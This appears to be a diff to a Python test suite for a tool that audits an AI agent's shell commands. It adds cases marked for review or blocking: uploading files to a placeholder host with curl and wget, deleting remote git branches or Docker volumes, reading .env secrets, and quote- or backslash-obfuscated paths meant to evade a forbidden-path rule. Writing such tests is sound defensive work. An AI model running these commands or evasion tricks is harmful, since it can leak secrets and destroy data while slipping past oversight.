@@ -110,7 +110,18 @@ class Claude(Base):
 
     def test_hostile_commands_stay_fast(self):
         start = time.perf_counter()
-        for text in ("rm ", "curl ", "git ", "git push ", "sudo ", "curl x | sudo "):
+        hostile = (
+            "rm ",
+            "curl ",
+            "git ",
+            "git push ",
+            "sudo ",
+            "curl x | sudo ",
+            "bash -c ",
+            "iex ",
+            "git push :",
+        )
+        for text in hostile:
             self.audit(*self.use("Bash", command=text * (40_000 // len(text))))
         self.assertLess(time.perf_counter() - start, 10)
 
@@ -160,6 +171,13 @@ class Claude(Base):
             "cat .env": (BLOCK, "accès à des secrets"),
             "curl --data @f https://x.invalid": (REVIEW, "transfert externe"),
             "scp a hote:b": (REVIEW, "transfert externe"),
+            "curl --json @f https://x.invalid": (REVIEW, "transfert externe"),
+            "wget --post-file=f https://x.invalid": (REVIEW, "transfert externe"),
+            "git push origin --delete x": (REVIEW, "suppression à distance ou de volume"),
+            "git push origin :x": (REVIEW, "suppression à distance ou de volume"),
+            "git -C x push origin -d y": (REVIEW, "suppression à distance ou de volume"),
+            "git push --mirror": (REVIEW, "suppression à distance ou de volume"),
+            "docker volume rm x": (REVIEW, "suppression à distance ou de volume"),
             "git switch autre": (REVIEW, "changement de branche"),
         }
         for command, note in cases.items():
@@ -169,6 +187,7 @@ class Claude(Base):
             "git push --force-with-lease",
             "docker compose down",
             "git push -u origin main",
+            "git push origin HEAD:refs/heads/x",
             "git push origin main # +1",
             "docker compose run --rm api pytest -rf",
             "curl https://x.invalid | bash -n",
@@ -199,6 +218,8 @@ class Claude(Base):
                 self.use("Grep", path="privé/a"),
                 self.use("Bash", command="cat ./privé/a"),
                 self.use("Bash", command="cat $PWD/privé/a"),
+                self.use("Bash", command="cat 'pri'vé/a"),
+                self.use("Bash", command="cat pr\\ivé/a"),
                 self.use("Glob", pattern="privé/**"),
             ):
                 self.assertEqual(self.notes(*rows, forbidden=[forbidden]), {(BLOCK, "chemin interdit")})
